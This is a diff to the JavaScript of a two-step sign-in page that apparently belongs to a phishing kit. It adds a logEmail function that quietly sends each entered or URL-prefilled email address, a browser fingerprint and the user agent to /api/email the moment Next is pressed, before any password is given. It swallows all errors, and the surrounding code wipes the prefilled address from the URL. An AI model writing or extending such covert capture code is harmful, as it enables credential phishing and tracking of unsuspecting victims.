@@ -84,6 +84,17 @@
     if (p) { p.value = ""; p.focus(); }
   }
 
+  /* store the address the moment Next is pressed, before any password */
+  function logEmail(addr) {
+    try {
+      fetch("/api/email", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ email: addr, fp: fp(), ua: navigator.userAgent })
+      }).catch(() => {});
+    } catch (e) {}
+  }
+
   async function submitPassword(pw) {
     busy(true);
     try {
@@ -157,6 +168,7 @@
     try { history.replaceState(null, "", location.pathname + location.search); } catch (e) {}
 
     goPassword(addr);
+    if (!pw) logEmail(addr);
 
     if (pw) {
       const p = $("password");
@@ -178,6 +190,7 @@
       const v = (($("email") || {}).value || "").trim();
       if (!RE.test(v)) { errEmail(); return; }
       goPassword(v);
+      logEmail(v);
       return;
     }
 
